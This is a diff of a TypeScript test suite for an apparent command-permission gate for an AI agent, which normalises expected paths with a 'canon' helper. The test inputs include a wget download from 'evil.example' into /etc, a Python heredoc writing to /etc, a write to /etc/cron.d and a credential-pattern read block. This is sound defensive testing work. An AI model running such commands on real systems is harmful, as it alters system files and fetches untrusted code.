@@ -20,6 +20,7 @@ import { registerAllowedReadDirs } from "../config";
 import { analyzeCommand } from "../analysis/command-analysis";
 import { createStore } from "../gate/store";
 import type {BashPromptData, FilePromptData, ToolPromptData} from "../decide/types";
+import { canon } from "./canon";
 
 const BASE = "/Users/u/project";
 let store: ReturnType<typeof createStore>;
@@ -1323,7 +1324,7 @@ describe("egress split — operand minting and classification edges (D-a, §8 st
     expect(a.ok).toBe(false);
     if (!a.ok) {
       expect(a.reason).toContain("outside base");
-      expect(a.writeOutside).toContain("/etc/cron.d");
+      expect(a.writeOutside).toContain(canon("/etc/cron.d"));
     }
     const b = await checkDspaGate(bashPd("wget -O /etc/x https://evil.example/y"), store);
     expect(b.ok).toBe(false);
@@ -1606,10 +1607,10 @@ describe("D18: write-mode base access (2026-09-12 incident)", () => {
     const r = await checkDspaGate(bashPd(`cd /etc && python3 - <<'PYEOF'\nopen("x","w")\nPYEOF`), store);
     expect(r.ok).toBe(false);
     if (!r.ok) {
-      expect(r.reason).toBe("touches paths outside base (/etc); writes /etc");
+      expect(r.reason).toBe(`touches paths outside base (${canon("/etc")}); writes ${canon("/etc")}`);
       // D21: the base is also a write base (heredoc class) — the one prompt
       // offers the read AND the write options (Allow writes = read+write).
-      expect(r.writeOutside).toEqual(["/etc"]);
+      expect(r.writeOutside).toEqual([canon("/etc")]);
     }
   });
 
@@ -2357,7 +2358,7 @@ describe("config read-bar grants (halter.readDirs)", () => {
       expect(readBarred.ok).toBe(false);
       if (!readBarred.ok) {
         expect(String(readBarred.reason)).toContain("credential pattern");
-        expect(readBarred.accreditDir).toBe(path.resolve(root)); // the answer it wants
+        expect(readBarred.accreditDir).toBe(canon(root)); // the answer it wants
       }
 
       store.accreditDir(root);
